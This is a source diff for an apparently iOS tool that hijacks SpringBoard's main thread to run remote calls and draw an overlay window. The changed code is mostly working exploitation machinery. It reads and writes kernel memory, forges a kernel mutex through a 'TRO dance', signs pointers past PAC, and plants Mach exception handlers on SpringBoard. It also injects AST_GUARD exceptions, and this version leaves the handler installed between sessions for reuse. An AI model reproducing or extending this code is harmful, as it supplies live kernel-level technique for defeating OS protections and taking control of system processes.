@@ -233,6 +233,21 @@ static uint64_t gRCDuoOverlayWindow;
 static pid_t gRCDuoLastSpringBoardPID = -1;
 /* Set only while krw_duo_remote_hide_overlay() runs its session. */
 static BOOL gRCDuoCleanupRequested;
+/* v5.7: the overlay session leaves its Mach exception action installed on
+ * SpringBoard's main thread and keeps the exception port receive right alive,
+ * so the stop session can park the same thread with a direct AST_GUARD write
+ * instead of repeating the TRO dance.  Repeating the dance forges the dummy
+ * thread's kernel mutex again; when a power-logging thread (PerfPowerServices
+ * PLCoalitionAgent) touches Demo's thread list during that window it can
+ * deadlock against the ANE model load, starving watchdogd (watchdog panic).
+ * The held handler is only reused for the exact same SpringBoard pid/task/
+ * thread and action array; anything else falls back to the old dance. */
+static mach_port_t gRCDuoHeldExceptionPort = MACH_PORT_NULL;
+static pid_t gRCDuoHeldExceptionPID = 0;
+static uint64_t gRCDuoHeldExceptionTask = 0;
+static uint64_t gRCDuoHeldExceptionThread = 0;
+static uint64_t gRCDuoHeldExceptionActions = 0;
+static BOOL gRCDuoHeldExceptionInstalled = NO;
 /* App-supplied screen size (points) for positioning the pet window. */
 static double gRCDuoOverlayScreenWidth = 402.0;
 static double gRCDuoOverlayScreenHeight = 874.0;
@@ -11023,6 +11038,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     BOOL targetParked = NO;
     BOOL postTargetQuiesced = NO;
     BOOL targetNoPtrauthEnabled = NO;
+    BOOL reuseHeldHandler = NO;
     RCDuoPACSigner pacSigner;
     RCInitializePACSigner(&pacSigner);
     RCDuoExceptionMessage firstException = {0};
@@ -11186,13 +11202,41 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             @"target thread had unrecognized pre-existing exception actions");
         goto cleanup;
     }
-    if (originalActionsPointer != 0) {
+    reuseHeldHandler = !runOverlay && gRCDuoCleanupRequested &&
+        gRCDuoHeldExceptionInstalled &&
+        MACH_PORT_VALID(gRCDuoHeldExceptionPort) &&
+        gRCDuoHeldExceptionPID == springBoardPID &&
+        gRCDuoHeldExceptionTask == targetTask &&
+        gRCDuoHeldExceptionThread == targetThread &&
+        gRCDuoHeldExceptionActions != 0 &&
+        originalActionsPointer == gRCDuoHeldExceptionActions;
+    uint64_t heldGuardSlot = 0;
+    if (reuseHeldHandler) {
+        NSError *heldSlotError = nil;
+        if (!RCRead64(originalActionsPointer +
+                          (uint64_t)EXC_GUARD * 0x20,
+                      &heldGuardSlot, &heldSlotError,
+                      @"held EXC_GUARD action slot") ||
+            heldGuardSlot == 0) {
+            reuseHeldHandler = NO;
+            RCLog(logger,
+                @"RC DUO HANDLER held_invalid=1 action=0x%016llx guard_slot=0x%016llx error=%@",
+                originalActionsPointer, heldGuardSlot,
+                heldSlotError.localizedDescription ?: @"zero-slot");
+        }
+    }
+    if (reuseHeldHandler) {
+        RCLog(logger,
+            @"RC DUO HANDLER held_action=0x%016llx guard_slot=0x%016llx held_port=0x%x reuse=1 skipping_tro=1",
+            originalActionsPointer, heldGuardSlot, gRCDuoHeldExceptionPort);
+    } else if (originalActionsPointer != 0) {
         /* A previous RemoteCall process may have exited with its exception
          * action port still installed.  The persistent x1 state-mode bit is
          * the provenance marker that lets the next launch safely replace that
          * stale action through XNU.  Clear the dead port slots now, before
          * arming task_exc_guard, so no real guard violation can wedge the
          * thread in the kernel while the TRO helper is being prepared. */
+        gRCDuoHeldExceptionInstalled = NO;
         RCLog(logger,
             @"RC DUO HANDLER stale_action=0x%016llx provenance=no-ptrauth replacing=1 clearing_ports=1",
             originalActionsPointer);
@@ -11250,7 +11294,7 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             @"guard exception fields were not monotonic on H18");
         goto cleanup;
     }
-    if (originalActionsPointer != 0) {
+    if (originalActionsPointer != 0 && !reuseHeldHandler) {
         if (!RCClearInstalledExceptionActions(
                 targetThread, kRCDuoRemoteExceptionMask,
                 @"session-start", logger, &operationError)) goto cleanup;
@@ -11260,53 +11304,58 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         springBoardPID, targetProc, targetTask, targetThread, targetTro,
         targetCtid);
 
-    exceptionPort = RCCreateExceptionPort(&operationError);
-    if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
-    // Resolving each candidate costs several restored ANE reads. One live
-    // candidate is enough now that the blocked helper stack uses an exact
-    // retarget store rather than H18's unsigned max carrier.
-    enum { RCDummyCandidateCount = 1 };
-    mach_port_t candidateMach[RCDummyCandidateCount] = {0};
-    uint64_t candidateThread[RCDummyCandidateCount] = {0};
-    uint64_t candidateTro[RCDummyCandidateCount] = {0};
-    kern_return_t kr = KERN_FAILURE;
-    int selectedCandidate = -1;
-    for (unsigned candidate = 0; candidate < RCDummyCandidateCount;
-         ++candidate) {
-        NSError *candidateError = nil;
-        kr = thread_create(mach_task_self(), &candidateMach[candidate]);
-        BOOL resolved = kr == KERN_SUCCESS &&
-            RCResolvePortKobject(selfTask, candidateMach[candidate],
-                                 &candidateThread[candidate],
-                                 &candidateError) &&
-            RCReadPointer(candidateThread[candidate] + o->thread_t_tro,
-                          &candidateTro[candidate],
-                          &candidateError, @"dummy thread_ro");
-        if (resolved) {
-            selectedCandidate = (int)candidate;
-            break;
+    if (reuseHeldHandler) {
+        exceptionPort = gRCDuoHeldExceptionPort;
+    } else {
+        exceptionPort = RCCreateExceptionPort(&operationError);
+        if (!MACH_PORT_VALID(exceptionPort)) goto cleanup;
+        // Resolving each candidate costs several restored ANE reads. One live
+        // candidate is enough now that the blocked helper stack uses an exact
+        // retarget store rather than H18's unsigned max carrier.
+        enum { RCDummyCandidateCount = 1 };
+        mach_port_t candidateMach[RCDummyCandidateCount] = {0};
+        uint64_t candidateThread[RCDummyCandidateCount] = {0};
+        uint64_t candidateTro[RCDummyCandidateCount] = {0};
+        kern_return_t kr = KERN_FAILURE;
+        int selectedCandidate = -1;
+        for (unsigned candidate = 0; candidate < RCDummyCandidateCount;
+             ++candidate) {
+            NSError *candidateError = nil;
+            kr = thread_create(mach_task_self(), &candidateMach[candidate]);
+            BOOL resolved = kr == KERN_SUCCESS &&
+                RCResolvePortKobject(selfTask, candidateMach[candidate],
+                                     &candidateThread[candidate],
+                                     &candidateError) &&
+                RCReadPointer(candidateThread[candidate] + o->thread_t_tro,
+                              &candidateTro[candidate],
+                              &candidateError, @"dummy thread_ro");
+            if (resolved) {
+                selectedCandidate = (int)candidate;
+                break;
+            }
+            if (!resolved && candidateError) operationError = candidateError;
         }
-        if (!resolved && candidateError) operationError = candidateError;
-    }
-    if (selectedCandidate >= 0) {
-        dummyThreadMach = candidateMach[selectedCandidate];
-        dummyThread = candidateThread[selectedCandidate];
-        dummyTro = candidateTro[selectedCandidate];
-        RCLog(logger,
-            @"RC DUO DUMMY candidate=%d/%d tro=0x%016llx target=0x%016llx ordering=exact-no-order",
-            selectedCandidate + 1, RCDummyCandidateCount, dummyTro, targetTro);
-    }
-    for (unsigned candidate = 0; candidate < RCDummyCandidateCount;
-         ++candidate) {
-        if ((int)candidate == selectedCandidate ||
-            !MACH_PORT_VALID(candidateMach[candidate])) continue;
-        thread_terminate(candidateMach[candidate]);
-        mach_port_deallocate(mach_task_self(), candidateMach[candidate]);
-    }
-    if (!MACH_PORT_VALID(dummyThreadMach)) {
-        if (!operationError) operationError = RCError(42,
-            @"dummy thread could not be resolved for the TRO dance");
-        goto cleanup;
+        if (selectedCandidate >= 0) {
+            dummyThreadMach = candidateMach[selectedCandidate];
+            dummyThread = candidateThread[selectedCandidate];
+            dummyTro = candidateTro[selectedCandidate];
+            RCLog(logger,
+                @"RC DUO DUMMY candidate=%d/%d tro=0x%016llx target=0x%016llx ordering=exact-no-order",
+                selectedCandidate + 1, RCDummyCandidateCount, dummyTro,
+                targetTro);
+        }
+        for (unsigned candidate = 0; candidate < RCDummyCandidateCount;
+             ++candidate) {
+            if ((int)candidate == selectedCandidate ||
+                !MACH_PORT_VALID(candidateMach[candidate])) continue;
+            thread_terminate(candidateMach[candidate]);
+            mach_port_deallocate(mach_task_self(), candidateMach[candidate]);
+        }
+        if (!MACH_PORT_VALID(dummyThreadMach)) {
+            if (!operationError) operationError = RCError(42,
+                @"dummy thread could not be resolved for the TRO dance");
+            goto cleanup;
+        }
     }
 
     void *getpidSymbol = dlsym(RTLD_DEFAULT, "getpid");
@@ -11389,44 +11438,69 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
         goto cleanup;
     }
 
-    exception_mask_t masks = kRCDuoRemoteExceptionMask;
-    RCDuoTROPostWakePlan postWake = {
-        .triggerAddress = astWordAddress,
-        .triggerValue = astWord,
-        .restoreAddress = { machInfoAddress, codeAddress },
-        .restoreValue = { originalMachInfo, originalCode },
-    };
-    RCDuoGuardArmPlan guardArm = {
-        .guardWordAddress = guardWordAddress,
-        .deliverGuardWord = deliverGuardWord,
-        .machInfoAddress = machInfoAddress,
-        .machInfo = machInfo,
-        .codeAddress = codeAddress,
-        .guardCode = guardCode,
-    };
     guardPatched = YES;
     guardFieldsPatched = YES;
-    if (!RCSetExceptionPortWithTRODance(
-            selfTask, targetTask, targetThread,
-            targetTro,
-            targetCtid,
-            dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort,
-            EXCEPTION_STATE | MACH_EXCEPTION_CODES,
-            ARM_THREAD_STATE64, &postWake, &guardArm,
-            &actionsMayBeInstalled, &dummyMutexSafe, NULL,
-            logger, &operationError)) goto cleanup;
-    actionsMayBeInstalled = YES;
-    // The worker arms the guard fields and issues AST_GUARD only after the
-    // exception action is live; the validated exception message is the
-    // authoritative completion proof.
-    injectionPatched = YES;
-    RCLog(logger,
-        @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued armed=worker-trigger",
-        RCASTGuard, guardCode);
+    if (reuseHeldHandler) {
+        actionsMayBeInstalled = YES;
+        /* The overlay session left its exception-action slots pointing at the
+         * held port on this exact SpringBoard thread.  Write the prevalidated
+         * guard fields directly and raise AST_GUARD; no TRO helper, dummy
+         * thread, or forged mutex is involved in the stop session. */
+        if (!RCWriteMonotonicMax64(machInfoAddress, machInfo, &operationError,
+                                   @"held-port mach_exc info") ||
+            !RCWriteMonotonicMax64(codeAddress, guardCode, &operationError,
+                                   @"held-port mach_exc code") ||
+            !RCWrite64(guardWordAddress, deliverGuardWord, &operationError,
+                       @"held-port task_exc_guard")) goto cleanup;
+        injectionPatched = YES;
+        if (!RCWriteMonotonicMax64(astWordAddress, astWord, &operationError,
+                                   @"held-port AST_GUARD")) goto cleanup;
+        RCLog(logger,
+            @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued armed=held-port",
+            RCASTGuard, guardCode);
+        if (!RCWaitException(exceptionPort, &firstException, 10000,
+                             &operationError,
+                             @"SpringBoard EXC_GUARD held-port")) {
+            goto cleanup;
+        }
+    } else {
+        exception_mask_t masks = kRCDuoRemoteExceptionMask;
+        RCDuoTROPostWakePlan postWake = {
+            .triggerAddress = astWordAddress,
+            .triggerValue = astWord,
+            .restoreAddress = { machInfoAddress, codeAddress },
+            .restoreValue = { originalMachInfo, originalCode },
+        };
+        RCDuoGuardArmPlan guardArm = {
+            .guardWordAddress = guardWordAddress,
+            .deliverGuardWord = deliverGuardWord,
+            .machInfoAddress = machInfoAddress,
+            .machInfo = machInfo,
+            .codeAddress = codeAddress,
+            .guardCode = guardCode,
+        };
+        if (!RCSetExceptionPortWithTRODance(
+                selfTask, targetTask, targetThread,
+                targetTro,
+                targetCtid,
+                dummyThreadMach, dummyThread, dummyTro, masks, exceptionPort,
+                EXCEPTION_STATE | MACH_EXCEPTION_CODES,
+                ARM_THREAD_STATE64, &postWake, &guardArm,
+                &actionsMayBeInstalled, &dummyMutexSafe, NULL,
+                logger, &operationError)) goto cleanup;
+        actionsMayBeInstalled = YES;
+        // The worker arms the guard fields and issues AST_GUARD only after the
+        // exception action is live; the validated exception message is the
+        // authoritative completion proof.
+        injectionPatched = YES;
+        RCLog(logger,
+            @"RC DUO INJECT ast=0x%x code=0x%016llx state=issued armed=worker-trigger",
+            RCASTGuard, guardCode);
 
-    if (!RCWaitException(exceptionPort, &firstException, 10000,
-                         &operationError, @"SpringBoard EXC_GUARD")) {
-        goto cleanup;
+        if (!RCWaitException(exceptionPort, &firstException, 10000,
+                             &operationError, @"SpringBoard EXC_GUARD")) {
+            goto cleanup;
+        }
     }
     firstExceptionReceived = YES;
     if (!RCExceptionIsInjectedGuard(&firstException, guardCode)) {
@@ -11436,9 +11510,21 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             firstException.codeCount ? firstException.code[0] : 0]);
         goto cleanup;
     }
-    if (!RCDuoWorkerIOTRORestore(gRCDuoWorkerIO,
-                                  &operationError)) goto cleanup;
-    postWakeRestored = YES;
+    if (reuseHeldHandler) {
+        /* The held-port trigger has no worker post-wake script to restore the
+         * two mach_exc words; restore them here, then drain the carrier. */
+        if (!RCWrite64(machInfoAddress, originalMachInfo, &operationError,
+                       @"held-port mach_exc info restore") ||
+            !RCWrite64(codeAddress, originalCode, &operationError,
+                       @"held-port mach_exc code restore")) goto cleanup;
+        if (!RCQuiesceTransport(180000, logger, &operationError,
+                                @"held-port-guard-restore")) goto cleanup;
+        postWakeRestored = YES;
+    } else {
+        if (!RCDuoWorkerIOTRORestore(gRCDuoWorkerIO,
+                                      &operationError)) goto cleanup;
+        postWakeRestored = YES;
+    }
     guardFieldsPatched = NO;
     injectionPatched = NO;
     RCLog(logger,
@@ -11589,18 +11675,27 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
     // BAD_ACCESS.  A rejected restore reply re-faults 0x401 (BAD_ACCESS), so
     // keep that slot until after the restore is verified; GUARD (the class a
     // real system guard violation would use) is already gone before the target
-    // resumes.
-    if (!RCClearInstalledExceptionActions(
-            targetThread,
-            kRCDuoRemoteExceptionMask & ~EXC_MASK_BAD_ACCESS,
-            @"pre-reply", logger, &operationError)) goto cleanup;
+    // resumes.  The overlay session keeps every slot installed: the stop
+    // session reuses the same held port (held-port path) instead of repeating
+    // the TRO dance, and the reuse-hide session clears all slots at once only
+    // after its restore is verified.
+    if (!runOverlay && !reuseHeldHandler) {
+        if (!RCClearInstalledExceptionActions(
+                targetThread,
+                kRCDuoRemoteExceptionMask & ~EXC_MASK_BAD_ACCESS,
+                @"pre-reply", logger, &operationError)) goto cleanup;
+    } else {
+        RCLog(logger,
+            @"RC DUO ACTIONS phase=pre-reply cleared=0 deferred=1 handler=held");
+    }
     if (!RCPrepareCrossProcessExceptionReply(
             targetThread, targetOriginalOptions, @"restore", logger,
             &operationError)) goto cleanup;
     RCLog(logger,
-          @"RC DUO RESTORE fields=exact state=%@ handler=clearing",
+          @"RC DUO RESTORE fields=exact state=%@ handler=%@",
           validReturnTrap ? @"no-ptrauth-first-exception" :
-                            @"second-exception-verbatim");
+                            @"second-exception-verbatim",
+          (runOverlay || reuseHeldHandler) ? @"held" : @"clearing");
     if (!RCReplyException(&returnException, &restoreState, &operationError,
                           @"SpringBoard original state")) goto cleanup;
     returnExceptionReplied = YES;
@@ -11627,13 +11722,59 @@ static BOOL RCRunDuoRemoteCall(BOOL runOverlay,
             targetIdentityValid ? &targetIdentity : NULL, &operationError,
             @"post-restore liveness")) goto cleanup;
     RCLog(logger, @"RC DUO RESTORE verified=1 repeat_exception=0");
+    if (runOverlay) {
+        /* Record the live exception-action array while the reply read
+         * session is still open; the stop session compares this exact
+         * pointer before reusing the held port instead of the TRO dance. */
+        uint64_t heldTro = 0, heldActions = 0;
+        NSError *heldError = nil;
+        if (RCReadPointer(targetThread + o->thread_t_tro, &heldTro,
+                          &heldError, @"held handler thread_ro") &&
+            heldTro &&
+            RCRead64(heldTro + o->thread_ro_exc_actions, &heldActions,
+                     &heldError, @"held handler actions") && heldActions) {
+            gRCDuoHeldExceptionPort = exceptionPort;
+            gRCDuoHeldExceptionPID = springBoardPID;
+            gRCDuoHeldExceptionTask = targetTask;
+            gRCDuoHeldExceptionThread = targetThread;
+            gRCDuoHeldExceptionActions = heldActions;
+            gRCDuoHeldExceptionInstalled = YES;
+            RCLog(logger,
+                @"RC DUO HANDLER held=1 pid=%d task=0x%016llx thread=0x%016llx actions=0x%016llx port=0x%x",
+                springBoardPID, targetTask, targetThread, heldActions,
+                exceptionPort);
+        } else {
+            RCLog(logger,
+                @"RC DUO HANDLER held=0 reason=actions-read-failed error=%@",
+                heldError.localizedDescription ?: @"unknown");
+        }
+    }
 
-    // The target is running again.  Clear the last (BAD_ACCESS) handler slot
-    // so no dead-port handler survives the app process on SpringBoard's main
-    // thread (a later real guard would wedge there).
-    if (!RCClearInstalledExceptionActions(
-            targetThread, EXC_MASK_BAD_ACCESS, @"post-restore", logger,
-            &operationError)) goto cleanup;
+    // The target is running again.  The overlay session leaves its handler
+    // slots installed so the stop session can reuse the held port directly;
+    // a reuse-hide session clears every held slot now that SpringBoard is
+    // running; the legacy/fallback path keeps its BAD_ACCESS cleanup.
+    if (runOverlay) {
+        RCLog(logger,
+            @"RC DUO ACTIONS phase=post-restore cleared=0 deferred=1 handler=held");
+    } else if (reuseHeldHandler) {
+        if (!RCClearInstalledExceptionActions(
+                targetThread, kRCDuoRemoteExceptionMask, @"post-restore",
+                logger, &operationError)) goto cleanup;
+        RCLog(logger,
+            @"RC DUO HANDLER released=1 pid=%d thread=0x%016llx",
+            springBoardPID, targetThread);
+        gRCDuoHeldExceptionInstalled = NO;
+        gRCDuoHeldExceptionPort = MACH_PORT_NULL;
+        gRCDuoHeldExceptionPID = 0;
+        gRCDuoHeldExceptionTask = 0;
+        gRCDuoHeldExceptionThread = 0;
+        gRCDuoHeldExceptionActions = 0;
+    } else {
+        if (!RCClearInstalledExceptionActions(
+                targetThread, EXC_MASK_BAD_ACCESS, @"post-restore", logger,
+                &operationError)) goto cleanup;
+    }
 
     // All objects targeted by delayed models (dummy and PAC helpers included)
     // remain alive until this drain completes.  SpringBoard is already running
